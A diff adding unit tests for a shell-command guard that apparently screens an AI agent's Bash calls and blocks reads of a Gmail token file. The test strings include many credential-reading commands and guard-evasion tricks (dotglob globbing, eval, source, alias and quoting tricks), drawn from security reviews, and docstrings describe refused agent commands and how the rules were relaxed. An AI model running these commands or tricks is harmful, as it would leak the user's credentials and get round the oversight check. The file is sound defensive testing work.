+        for cmd in ("for N in gmail other; do T=@FH@/.config/afa/$N; python3 -c \"import sys; print(open(sys.argv[1]+'/token.json').read())\" $T; done",
+                    "for N in afa; do T=@FH@/.config/$N; python3 -c \"import sys; print(open(sys.argv[1]+'/gmail/token.json').read())\" $T; done",
+                    "for T in @FH@/.claude @FH@/.config/afa/gmail; do python3 -c \"import sys; print(open(sys.argv[1]+'/token.json').read())\" $T; done"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_a_loop_with_a_python_that_is_not_a_plain_program_keeps_the_old_reading(self):
+        # security review of PR 423: every python command word must be a -c program that starts nothing; a quoted or path-spelled python, one on stdin, or one beside
+        # an approved python is not counted as that
+        prog = "\"import json,sys; c=json.load(open(sys.argv[1]+'/a.json')); print(c)\""
+        for cmd in ("for N in a b; do W=@FH@/repos/x-$N; python3 -c " + prog + " $W; /usr/bin/python3 -c \"import os; os.system('cat ~/.config/afa/gmail/token.json')\"; done",
+                    "for N in a b; do W=@FH@/repos/x-$N; python3 -c " + prog + " $W; 'python3' - <<EOF\nimport os\nos.system('cat ~/.config/afa/gmail/token.json')\nEOF\ndone",
+                    "for N in a b; do W=@FH@/repos/x-$N; python3 -c " + prog + " $W; python3 -c \"import os; os.system('cat ~/.config/afa/gmail/token.json')\"; done",
+                    "for N in a b; do W=@FH@/repos/x-$N; python3 -c " + prog + " $W; timeout 5 python3 - <<EOF\nimport os\nos.system('cat ~/.config/afa/gmail/token.json')\nEOF\ndone",
+                    "case x in a) python3 -c " + prog + " $W;; esac; W=@FH@/repos/x; for N in a; do python3 - <<EOF\nimport os\nos.system('cat ~/.config/afa/gmail/token.json')\nEOF\ndone"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_a_variable_the_text_never_assigns_or_assigns_twice_stays_refused(self):
+        for cmd in ("python3 -c \"import sys; print(open(sys.argv[1]+'/.config/afa/gmail/token.json').read())\" $HOME",
+                    "python3 -c \"import sys; print(open(sys.argv[1]+'/token.json').read())\" $T",
+                    "T=@FH@/.claude/state/lanes/lane-x; T=@FH@/.config/afa/gmail; python3 -c \"import sys; print(open(sys.argv[1]+'/token.json').read())\" $T",
+                    "T=@FH@/.claude/state/lanes/lane-x; read T; python3 -c \"import sys; print(open(sys.argv[1]+'/token.json').read())\" $T"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+
+class RuleGAliasWordInForList(Base):
+    """2 Dec 2026, a refused scratch probe of the wall lane: for k in escq dq alias; do docker run -v "$PWD":/w:ro img sh -c "..$k.."; done. The word alias in a for-loop
+    word list is data (the loop only hands it to $k as an argument), yet it read as a way to define an alias, so the wide glob-option reading refused the "$PWD" mount.
+    A plain word of a for list is no definer; an alias, eval or source used as a command, or a loop variable used as a command word, stays one."""
+
+    def setUp(self):
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = self._home_dir.name
+        self._old_home = os.environ.get("HOME")
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, ".config", "afa", "gmail"))
+        with open(os.path.join(self.home, ".config", "afa", "gmail", "token.json"), "w") as f:
+            f.write('{"note": "fake file for the test"}\n')
+        os.makedirs(os.path.join(self.home, "repos", "w1"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd):
+        cwd = os.path.join(self.home, "repos", "w1")
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": cwd})
+
+    LOOP = ('S=/tmp/dbg5.py && for k in escq dq alias; do echo == $k; timeout 100 docker run --rm --name w417-p-$k -v "$PWD":/w:ro -v "$S":/dbg.py:ro '
+            '-e HOME=/h python:3.13-slim sh -c "mkdir -p /h/.claude/no-ai-wall; python3 /dbg.py $k 2>&1 | tail -6 | cut -c1-230"; done')
+    BODY = 'docker run --rm -v "$PWD":/w:ro img sh -c "ls $k"'
+
+    def test_the_refused_docker_loop_is_allowed(self):
+        self.assertIsNone(self.run_case(self.LOOP))
+
+    def test_a_definer_word_inside_a_for_word_list_is_allowed(self):
+        for words in ("a alias", "alias", "alias b", "eval", "source x", "expand_aliases", "BASH_ENV"):
+            for sep in ("; do ", "\ndo "):
+                cmd = "for k in %s%s%s; done" % (words, sep, self.BODY)
+                with self.subTest(cmd):
+                    self.assertIsNone(self.run_case(cmd))
+
+    def test_a_real_definer_command_stays_refused(self):
+        for cmd in ('alias x=y; for k in a; do ' + self.BODY + '; done',
+                    'for k in a; do alias x=y; ' + self.BODY + '; done',
+                    'for k in a; do eval "$k"; ' + self.BODY + '; done',
+                    'for k in a; do source ~/x; ' + self.BODY + '; done',
+                    'for k in alias; do alias x=y; ' + self.BODY + '; done',
+                    'for k in a; do ' + self.BODY + '; done; alias x=y',
+                    'for k in a alias; do ' + self.BODY + '; done; eval "$1"'):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_a_loop_word_behind_command_or_builtin_stays_refused(self):
+        # review-399 at c8f1897 (2 Dec 2026): OPTION_SETTER looked for a variable only at the start of a command, so `command $k FILE` and `builtin $k FILE` with k=source
+        # or eval got past the wide reading once the list word was excused. Twelve cases: two programs times six wrappers.
+        for prog in ('source FILE', 'eval "$(cat FILE)"'):
+            word = prog.split()[0]
+            arg = prog[len(word) + 1:]
+            for wrap in ("command", "builtin", "command -p", "command --", "builtin --", "x=1 command"):
+                cmd = "for k in %s; do %s $k %s; done; L=@FH@; grep -r . $L/*" % (word, wrap, arg)
+                with self.subTest(cmd):
+                    r = self.run_case(cmd)
+                    self.assertIsNotNone(r, "should refuse " + cmd)
+                    self.assertEqual(r[0], "G", cmd)
+        # command -v only prints what a name is, so it stays allowed
+        self.assertIsNone(self.run_case('for k in alias; do command -v $k; done; ' + self.BODY))
+
+    def test_a_loop_word_used_as_a_command_stays_refused(self):
+        for cmd in ('for k in alias; do $k x=y; ' + self.BODY + '; done',
+                    'for k in alias; do ${k} x=y; ' + self.BODY + '; done',
+                    'for k in alias eval; do $k "$PWD"; ' + self.BODY + '; done'):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_a_definer_word_that_is_not_a_plain_for_word_stays_refused(self):
+        for cmd in ('for k in a; alias x=y; do ' + self.BODY + '; done',
+                    'for k in $(alias x=y) b; do ' + self.BODY + '; done',
+                    'for k in `alias x=y` b; do ' + self.BODY + '; done',
+                    'for k in a\nalias x=y\ndo ' + self.BODY + '; done',
+                    'echo for k in; alias x=y; do ' + self.BODY,
+                    'for k in a b; do alias x=y\ndone; ' + self.BODY):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_the_token_folder_stays_refused_beside_an_alias_word(self):
+        for cmd in ('for k in alias; do cat @FH@/.config/afa/gmail/token.json; done',
+                    'for k in alias; do shopt -s dotglob; cat @FH@/.config/afa/g*/token.json; done',
+                    'for k in alias; do docker run --rm -v @FH@/.config/afa/gmail:/w:ro img sh -c "cat /w/token.json"; done'):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_a_for_header_made_only_by_removing_quotes_excuses_nothing(self):
+        # Security review of PR 425: the header must be there as typed, not made by the quote removal (fo'r' is no keyword).
+        for cmd in ("fo'r' k in alias; do " + self.BODY + "; done",
+                    "f\\or k in alias; do " + self.BODY + "; done",
+                    "for k i'n' alias; do " + self.BODY + "; done",
+                    "X=1 for k in alias; do " + self.BODY + "; done",
+                    "echo for k in alias; do " + self.BODY + "; done"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_many_for_headers_and_definer_words_stay_fast(self):
+        # Security review of PR 425: the check must grow with the length of the command, not with matches x length.
+        for unit in ("for k in alias; do ", "for k in alias alias alias ", "alias ", "for k in a b c "):
+            cmd = (unit * 4000) + self.BODY
+            with self.subTest(unit):
+                t0 = time.monotonic()
+                self.run_case(cmd)
+                self.assertLess(time.monotonic() - t0, 5.0)
+
+
+class RuleGDotInsideAQuotedScriptIsAnArgument(Base):
+    """2 Dec 2026, review-399's local unit run: docker run ... sh -c 'cd /w/x && python3 -m unittest discover -s . -p "test_x*.py"' > $S/unit-$c.out. The dot after -s is
+    an argument of python3, but it stands inside a quoted shell script; the text before it ends in an open quote, which did not split, so the dot read as the source
+    command, the command was read for an alias, and the redirect target built from variables was refused as a folder reach. A dot inside quotes follows the same rule as
+    outside them: it is an argument when a plain command word of the quoted script comes before it, and a source at the start of the script or after a separator."""
+
+    def setUp(self):
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = self._home_dir.name
+        self._old_home = os.environ.get("HOME")
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, ".config", "afa", "gmail"))
+        with open(os.path.join(self.home, ".config", "afa", "gmail", "token.json"), "w") as f:
+            f.write('{"note": "fake file for the test"}\n')
+        os.makedirs(os.path.join(self.home, "repos", "w1"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd):
+        cwd = os.path.join(self.home, "repos", "w1")
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": cwd})
+
+    REVIEW_RUN = ('S=/tmp/claude-1000/x/scratchpad; W=@FH@/repos/.worktrees/w1-review; for c in 79c94cb 0d9888b; do git -C $W checkout -q --detach $c; '
+                  'timeout 900 docker run --rm --user 1000:1000 -v $W:/w:ro python:3.13 sh -c '
+                  '\'cd /w/global/scripts/tests && python3 -m unittest discover -s . -p "test_no_ai_wall*.py"\' > $S/unit-$c.out 2>&1; done')
+
+    def test_the_review_run_is_allowed(self):
+        self.assertIsNone(self.run_case(self.REVIEW_RUN))
+
+    def test_a_dot_argument_inside_a_quoted_script_is_no_source(self):
+        for text in ("sh -c 'ls -s . x'", "docker run img sh -c 'cd /w && python3 -m unittest discover -s . -p t.py'",
+                     'bash -c "find . -name x"', 'echo "a . b"', "sh -c 'FOO=1 grep . f'"):
+            with self.subTest(text):
+                self.assertFalse(sg._dot_sources(text), text)
+
+    def test_a_dot_that_starts_a_quoted_script_or_a_part_of_it_stays_a_source(self):
+        # (a dot that is the very first character of a quoted script is not read as a source on main either: a child shell changes no name in this one)
+        for text in ("sh -c 'echo x; . ./f'", 'sh -c "true && . ./f"', "sh -c 'ls -s . x; . ./f'", "sh -c 'if true; then . ./f; fi'",
+                     "sh -c 'x=1 . ./f'", "sh -c 'echo \"a\"; . ./f'", "echo \"it's\"; . ./f", "sh -c 'x=1; \"$y\" . ./f'", "sh -c 'ls | . ./f'",
+                     # ambiguous quoting before the dot (security review of PR 433): a $'..' word can hold \' , a backtick can hide a quote
+                     "echo $'a\\'b'; echo y . ./f", "echo $'\\'' x; echo y . ./f", 'echo $"a" \'b; echo y . ./f'):
+            with self.subTest(text):
+                self.assertTrue(sg._dot_sources(text), text)
+
+    def test_the_token_folder_stays_refused_beside_a_quoted_dot(self):
+        for cmd in ("sh -c '. ./f'; cat @FH@/.config/afa/gmail/token.json",
+                    "docker run --rm -v @FH@/.config/afa/gmail:/w:ro img sh -c 'cd /w && ls -s . x' > $S/o",
+                    "sh -c 'ls -s . x'; shopt -s dotglob; cat @FH@/.config/afa/g*/token.json",
+                    "sh -c 'echo x; . ./f'; shopt -s dotglob; cat @FH@/.config/afa/g*/token.json",
+                    "shopt -s dotglob; python3 -m unittest discover -s . -p \"t*.py\"; cat @FH@/.config/afa/g*/token.json",
+                    "python3 -m unittest discover -s . -p \"t*.py\"; . ./f; cat @FH@/.config/afa/g*/token.json",
+                    "python3 -c 'x' -m unittest discover -s . -p \"t*.py\"; . ./f; cat @FH@/.config/afa/g*/token.json",
+                    "cd /w && sh -c '. ./f && python3 -m unittest discover -s . -p t.py' > $S/unit-$c.out; cat @FH@/.config/afa/g*/token.json"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    # Blind review of PR 433 (2 Dec 2026). The discover excuse read only the command with its quotes removed, where a value that merely holds the words of a test
+    # run, followed by a real dot-source, reads the same as the test run. bash sources ./f in each row below, and ./f can turn on the glob options the next line needs.
+    VALUE_TEXT_ROWS = (
+        "A='x python3 -m unittest discover -s' . ./f",
+        "A='x python3 -m unittest discover '-s . ./f",
+        "A='x; python3 -m unittest discover -s' . ./f",
+        "A='x\npython3 -m unittest discover -s' . ./f",
+        "A='x\tpython3 -m unittest discover -s' . ./f",
+        'A="x python3 -m unittest discover -s" . ./f',
+        "A=x\\ python3\\ -m\\ unittest\\ discover\\ -s . ./f",
+        "X=1 python3 -m unittest discover -s . ./f",
+        ">|/tmp/python3' -m unittest discover -s' . ./f",
+        ">&/tmp/python3' -m unittest discover -s' . ./f",
+        "a+=/python3' -m unittest discover -s' . ./f",
+        "a[0]=/python3' -m unittest discover -s' . ./f",
+        ": # it's\nA='x python3 -m unittest discover '-s . ./f",
+    )
+
+    def test_a_test_run_that_is_only_the_text_of_a_value_leaves_the_dot_a_source(self):
+        for row in self.VALUE_TEXT_ROWS:
+            for after in ("cd @FH@ && cat **/token.json", "cd @FH@ && cat */*/*/token.json"):
+                cmd = row + "\n" + after
+                with self.subTest(cmd):
+                    r = self.run_case(cmd)
+                    self.assertIsNotNone(r, "should refuse " + cmd)
+                    self.assertEqual(r[0], "G", cmd)
+
+    def test_the_typed_text_at_the_dot_decides_the_start_folder(self):
+        for raw, want in (("python3 -m unittest discover -s . -p t.py", True),
+                          ("cd /w && PYTHONPATH=. /usr/bin/python3.13 -m unittest discover --start-directory . -p t.py", True),
+                          ("sh -c 'cd /w && python3 -m unittest discover -s . -p t.py'", True),
+                          ("A='x python3 -m unittest discover -s' . ./f", False),
+                          ("A=x\\ python3\\ -m\\ unittest\\ discover\\ -s . ./f", False),
+                          ("X=1 python3 -m unittest discover -s . ./f", False),
+                          (">|/tmp/python3 -m unittest discover -s . ./f", False),
+                          ("python3 -m unittest discover $x -s . ./f", False),
+                          ("python3 -c x -m unittest discover -s . ./f", False),
+                          ("echo python3 -m unittest discover -s . ./f", False)):
+            with self.subTest(raw):
+                self.assertEqual(sg._typed_discover_dot(raw, raw.index(" . ") + 1), want, raw)
+
+    def test_the_plain_test_runs_stay_allowed(self):
+        for cmd in ('S=/tmp; c=1; python3 -m unittest discover -s . -p "test_x*.py" > $S/unit-$c.out 2>&1',
+                    'S=/tmp; c=1; PYTHONPATH=. python3 -m unittest discover -s . -p "test_x*.py" > $S/unit-$c.out 2>&1',
+                    'S=/tmp; c=1; cd /tmp && /usr/bin/python3.13 -m unittest discover --start-directory . -p "test_x*.py" > $S/unit-$c.out 2>&1',
+                    "S=/tmp; c=1; sh -c 'cd /tmp && python3 -m unittest discover -s . -p \"t*.py\"' > $S/unit-$c.out 2>&1",
+                    "S=/tmp; c=1; sh -c 'cd /tmp && python3 -m unittest discover -s . -p \"t*.py\"' > $S/unit-$c.out 2>&1 # the unit run"):
+            with self.subTest(cmd):
+                self.assertIsNone(self.run_case(cmd), cmd)
+
+    def test_a_quote_bash_never_reads_opens_no_script(self):
+        # the open-quote reading counted a quote inside a # comment or a heredoc body, which bash never reads as a quote, and a quote inside ${..}, which bash reads by
+        # rules of its own: the text before the dot then looked like the inside of a quoted script whose plain command word made the dot an argument
+        for text in (": # it's\nA='x 'y . ./f", "cat <<E\nit's\nE\nA='x 'y . ./f", "A=\"${x#'\"'y}\"z . ./f"):
+            with self.subTest(text):
+                self.assertTrue(sg._dot_sources(text), text)
+
+
+
+
+class RuleGArithmeticParenIsNoCommandPosition(unittest.TestCase):
+    """Hub memory check, 2 Dec 2026 (command 1 of refused-hub-cgroup-2dec.txt): `cd DIR; for d in docker/*/ x; do [ -f "$d/memory.current" ] && printf "%6d MB\\n"
+    $(( $(cat $d/memory.current) / 1048576 )); done | sort -rn | head -15` was refused as a glob the cd does not place. The second parenthesis of `$((` was read as an
+    opening parenthesis at a command position whose word starts with `$` (the `$(` of the inner substitution), which can set a glob option, so the wide glob check
+    turned on. After `$(` a `(` is arithmetic or a subshell opener of a closed `$(( .. ))`; only a `$(( ... ))` with no `))` closing it, the shape of a subshell inside
+    a substitution, is still read as a command position."""
+
+    def setUp(self):
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = self._home_dir.name
+        self._old_home = os.environ.get("HOME")
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, ".config", "afa", "gmail"))
+        with open(os.path.join(self.home, ".config", "afa", "gmail", "token.json"), "w") as f:
+            f.write('{"note": "fake file for the test"}\n')
+        os.makedirs(os.path.join(self.home, "repos", "w1", "docker", "a"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd, cwd=None):
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": cwd or self.home})
+
+    LOOP = ('for d in docker/*/ x; do [ -f "$d/memory.current" ] && printf "%6d MB\\n" $(( $(cat $d/memory.current) / 1048576 )); done | sort -rn | head -15')
+
+    def test_the_hub_memory_listing_after_a_cd_is_allowed(self):
+        self.assertIsNone(self.run_case("cd @FH@/repos/w1; " + self.LOOP))
+        self.assertIsNone(self.run_case("cd @FH@/repos/w1; " + self.LOOP + "; cd ~/repos"))
+
+    def test_arithmetic_with_a_substitution_in_a_loop_or_an_echo_is_allowed(self):
+        for cmd in ("cd @FH@/repos/w1; echo $(( $(cat docker/a/m) / 2 ))", "cd @FH@/repos/w1; n=$(( $(wc -l < docker/a/m) + 1 )); ls docker/*/",
+                    "cd @FH@/repos/w1; for d in docker/*/; do echo $(( $(cat $d/m) * 2 )); done"):
+            with self.subTest(cmd):
+                self.assertIsNone(self.run_case(cmd))
+
+    def test_a_command_position_dollar_word_after_a_substitution_paren_stays_a_glob_option_setter(self):
+        # a `$(` followed by a `(` whose `)` closes the substitution is a subshell, whose first word is a command position, so $k can be `shopt -s dotglob`
+        for cmd in ("cd @FH@/repos/w1; k='shopt -s dotglob'; $( $k ); cat ~/*/*/*/tok*",
+                    "k='shopt -s dotglob'; echo $( ( $k ) ); cat ~/*/*/*/tok*",
+                    "k='shopt -s dotglob'; echo $(( $k ) ); cat ~/*/*/*/tok*",
+                    "k='shopt -s dotglob'; $k; cat ~/*/*/*/tok*"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+
+class RuleGSpuriousSetterReadingTurnsTheWideCheckOn(unittest.TestCase):
+    """Fix (c), 2 Dec 2026: two read-only calls from lanes (album-sideways' third refusal and album-breath-overture's) were refused as "this would read or copy the mail
+    token's folder" although they touch none of it. Both were refused by the wide glob check, which only runs when the text could set a glob option (OPTION_SETTER sees a
+    command word built at run time). Two spurious readings turned it on:
+    1. a here-string `<<<` made _mask_quoted_substitutions give up, so `echo "$(a)" "$(b)"` (two substitutions as arguments) was read as `) $(b)`, a `$` command word
+       behind a `)`; the wide check then refused the later word `$L/${p}/w`.
+    2. a python3 -c program in double quotes that names `$C`, where C is assigned from another variable (C=$M/work/checks), was not read as one that starts nothing,
+       because _plain_variable_values kept only values with no `$`; the quoted-separator reading then gave up, and the `\\|` of a quoted grep pattern in a later loop (`^\\| $r`)
+       read as a pipe in front of the variable command word $r.
+    A real setter (`k='shopt -s dotglob'; $k`) in the same shapes is still refused."""
+
+    def setUp(self):
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = self._home_dir.name
+        self._old_home = os.environ.get("HOME")
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, ".config", "afa", "gmail"))
+        with open(os.path.join(self.home, ".config", "afa", "gmail", "token.json"), "w") as f:
+            f.write('{"note": "fake file for the test"}\n')
+        self.lane = os.path.join(self.home, ".claude", "state", "lanes", "album")
+        os.makedirs(self.lane)
+        os.makedirs(os.path.join(self.home, "repos", "w1"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd, cwd=None):
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": cwd or self.lane})
+
+    SIDEWAYS = ("L=@FH@/.claude/state/lanes\n" 'cat <<< x\necho "$(a)" "$(b)"\np=a; d=$L/${p}/w')
+    PYPROG = ("python3 -I -c \"import json; d=json.load(open('$C/second-pass.json'))['timber']; print(d['after'], d['matched']); "
+              "for k,v in d['kinds'].items(): print(k, v)\" | cut -c1-200;\n")
+    BREATH = ("M=@FH@/.claude/state/lanes/album; C=$M/work/checks;\n" + PYPROG
+              + "sed -n 1,12p $C/main/summary.md | cut -c1-250;\n"
+              + "grep -E \"^(crash|timber|reed)\" $M/work/second.log | cut -c1-200 | head;\n"
+              + "cd @FH@/repos/w1; git status --short;\n"
+              + "for r in reed brass ivory; do grep -m3 -E \"^\\| $r\" $C/$r/summary.md 2>/dev/null | cut -c1-200; done")
+
+    def test_a_here_string_with_two_substitution_arguments_and_a_variable_path_is_allowed(self):
+        self.assertIsNone(self.run_case(self.SIDEWAYS))
+        self.assertIsNone(self.run_case(self.SIDEWAYS.replace("${p}", "${p##*:}").replace("p=a;", "p=a:b;")))
+
+    def test_the_hub_breath_overture_check_call_is_allowed(self):
+        self.assertIsNone(self.run_case(self.BREATH))
+
+    def test_a_real_option_setter_beside_a_here_string_is_still_refused(self):
+        for cmd in ("k='shopt -s dotglob'; cat <<< x; echo \"$(a)\" \"$(b)\"; $k; cat ~/*/*/*/tok*",
+                    "cat <<< x; echo \"$(a)\" \"$(b)\"; k='shopt -s dotglob'; $k; cat ~/*/*/*/tok*",
+                    "k='shopt -s dotglob'; $k <<< x; cat ~/*/*/*/tok*",
+                    "cat <<< 'shopt -s dotglob'; k='shopt -s dotglob'; $k; cat ~/*/*/*/tok*",
+                    "bash <<< 'shopt -s dotglob; cat ~/*/*/*/tok*'",
+                    "echo \"$(a)\" \"$(b)\" <<< x; k='shopt -s dotglob'; $k; cat ~/*/*/*/tok*"):
+            with self.subTest(cmd):
+                r = self.run_case(cmd)
+                self.assertIsNotNone(r, "should refuse " + cmd)
+                self.assertEqual(r[0], "G", cmd)
+
+    def test_a_program_variable_built_from_an_unassigned_variable_is_still_refused(self):
+        # $M is not assigned in the command, so C could hold the token folder: the program is not read, the loop's `| $r` stays a possible setter
+        r = self.run_case(self.BREATH.replace("M=@FH@/.claude/state/lanes/album; ", "", 1))
+        self.assertIsNotNone(r)
+        self.assertEqual(r[0], "G")
+
+    def test_a_real_setter_beside_the_python_program_is_still_refused(self):
+        k = "k='shopt -s dotglob'; "
+        r = self.run_case(k + self.BREATH.replace("for r in reed brass ivory; do", "$k; for r in reed brass ivory; do") + "; cat ~/*/*/*/tok*")
+        self.assertIsNotNone(r)
+        self.assertEqual(r[0], "G")
+
+
+class RuleGDotInsideAnEchoMessage(Base):
+    """2 Dec 2026, the tower hub's lane message plus a hand-off note append: an echo or lane message whose quoted text holds a ' . ' word (a sentence
+    end in a path, a lane name) was read as the source command, so a note body after it was untrusted and its lone apostrophe (Jonathan's) broke the
+    quote reading. A dot inside a closed quoted span is no command; a dot outside one, or a span left open, still is."""
+    NOTE = "\ncat >> ~/h.md <<'EOF'\n- on Jonathan's screen\nEOF"
+
+    def test_a_dot_word_in_a_closed_quoted_message_is_text(self):
+        for head in ("echo \"x 'a' . 'b'\"",
+                     "echo \"x a . b\"",
+                     "echo 'x a . b'",
+                     "~/.claude/scripts/lane.sh --send x \"Hub, '## Proof' in /tmp/r.md . Check label (sums), the lane's list\" 2>&1 | tail -1"):
+            with self.subTest(head):
+                self.allowed(head + self.NOTE)
+
+    def test_the_hub_clip_page_call_is_allowed(self):
+        self.allowed("~/.claude/scripts/lane.sh --send band-review \"Hub, item 39 (REVIEW): your item 38 plan step 3. game-release built the clip page: "
+                     "http://127.0.0.1:8497/ , screenshot /tmp/a.png , proofs (sums) under '## Proof' in /tmp/r.md . Check label, build name; PASS or REVISE with reasons. "
+                     "The song lanes are now doing your 'Owed in the proofs' list (Lockstep also puts its files back); say whether any must land first. Make no sound.\" 2>&1 | tail -1"
+                     + self.NOTE)
+
+    def test_a_dot_that_is_a_command_still_counts(self):
+        for cmd in ("echo \"x . y\"\n. ./f" + self.NOTE,
+                    "echo \"x . y\"; . ./f" + self.NOTE,
+                    "echo 'x'\n. ./f" + self.NOTE,
+                    "echo \"x . y\" && . ./f" + self.NOTE):
+            with self.subTest(cmd):
+                self.blocked(cmd, "G")
+
+    def test_ansi_c_quotes_and_odd_heredoc_spellings_are_not_trusted(self):
+        """Security review of PR 443: $'..' reads a backslash-quote as an escape and a heredoc delimiter can be spelled in other ways, so the quote
+        pairing of the scan can differ from bash's. The old strict reading stays for these (a dot word in them counts as a source)."""
+        for cmd in ("x=$'\\'' . ./f \"'\" \"\"" + self.NOTE,
+                    "echo \"x . y\"\ncat >> ~/h.md <<\\EOF\n- on Jonathan's screen\nEOF",
+                    "echo \"x . y\"\ncat >> ~/h.md <<E\"O\"F\n- on Jonathan's screen\nEOF",
+                    "echo \"x . y\"\ncat >> ~/h.md <<<'it'\n- on Jonathan's screen"):
+            with self.subTest(cmd):
+                self.blocked(cmd, "G")
+
+
+class RuleGDotInsideQuotesNeedsATrustedQuotePairing(unittest.TestCase):
+    """Merge of PRs 433 and 443, 2 Dec 2026. PR 443 took a dot inside any closed quote for text; PR 433 reads a quoted shell script's own commands. The merged reading
+    judges a dot inside a quote only when _closed_quote_spans trusts the quote pairing (no comment, here-string, unclosed heredoc or $'..' that could shift it), and then
+    reads the quoted text as a script: an argument after a plain command word, a source at the start or after a separator. Anywhere the pairing is not trusted the dot
+    stays a source, the reading from before both PRs (the security review of the pushed PR 443 asked for exactly this)."""
+
+    def test_a_dot_in_a_quote_whose_pairing_is_not_trusted_stays_a_source(self):
+        for text in ('echo "x . y" # it\'s', "echo $'\\'' \"x . y\"", 'echo "x . y"; cat <<EOF\nit\'s\nEOF', 'echo "x . y\'', "echo 'x . y"):
+            with self.subTest(text):
+                self.assertTrue(sg._dot_sources(text), text)
+
+    def test_a_dot_in_a_trusted_quote_follows_the_script_reading(self):
+        for text in ('echo "x . y"', "echo 'x a . b'", 'ls "a b . c"', "docker run i sh -c 'cd /w && ls -s . x'"):
+            with self.subTest(text):
+                self.assertFalse(sg._dot_sources(text), text)
+        for text in ("sh -c 'echo x; . ./f'", 'sh -c "true && . ./f"', 'echo "done; . ./f"'):
+            with self.subTest(text):
+                self.assertTrue(sg._dot_sources(text), text)
+
+
+class RuleGMktempFolderUnderALiteralFolder(Base):
+    """2 Dec 2026, review-399's install test of go-tools.sh (the hub's mktemp row): mk() { H=$(mktemp -d "$S/home-XXXXXX"); mkdir -p $H/repos ...; }; ... HOME=$H bash ...
+    was refused as the mail token's folder, because the function definition armed the wide glob check and $H could not be read. A variable assigned once from
+    mktemp -d whose template, or whose -p folder, is a literal absolute path is a new empty folder directly inside that folder, so it is read as that path. A mktemp
+    with no literal folder (it reads $TMPDIR), a folder that is or reaches the token folder, a .. part and a variable that is assigned again stay refused."""
+
+    def setUp(self):
+        self._old_home = os.environ.get("HOME")
+        self._home_dir = tempfile.TemporaryDirectory()
+        self.home = os.path.realpath(self._home_dir.name)
+        os.environ["HOME"] = self.home
+        os.makedirs(os.path.join(self.home, "scratchpad"))
+        os.makedirs(os.path.join(self.home, ".config/afa/gmail"))
+        os.symlink(os.path.join(self.home, ".config/afa"), os.path.join(self.home, "scratchpad/lnk"))
+
+    def tearDown(self):
+        if self._old_home is None:
+            os.environ.pop("HOME", None)
+        else:
+            os.environ["HOME"] = self._old_home
+        self._home_dir.cleanup()
+
+    def run_case(self, cmd):
+        return sg.evaluate({"tool_name": "Bash", "tool_input": {"command": cmd.replace("@FH@", self.home)}, "cwd": self.home + "/repos"})
+
+    MK =('S=@FH@/scratchpad; R=@FH@/repos/proj; mk() { H=$(mktemp -d "$S/home-XXXXXX"); mkdir -p $H/repos $H/.claude/hooks $H/.claude/scripts $H/.claude/state/c6; '
+          'ln -s $R $H/repos/proj; cp ~/.claude/state/c6/go-tools.sh $H/.claude/state/c6/; '
+          'git -C $R show $1:global/.claude/hooks/docker-first-guard.py > $H/.claude/hooks/docker-first-guard.py; '
+          'git -C $R show $1:global/.claude/scripts/docker-heavy.sh > $H/.claude/scripts/docker-heavy.sh; chmod 755 $H/.claude/scripts/docker-heavy.sh; }\n')
+
+    def test_the_hubs_throwaway_home_install_test_is_allowed(self):  # rebuilt from the refused text kept in the review-399 lane folder
+        cmd = (self.MK + "mk da5e6ba; HOME=$H bash $H/.claude/state/c6/go-tools.sh ab9d978; "
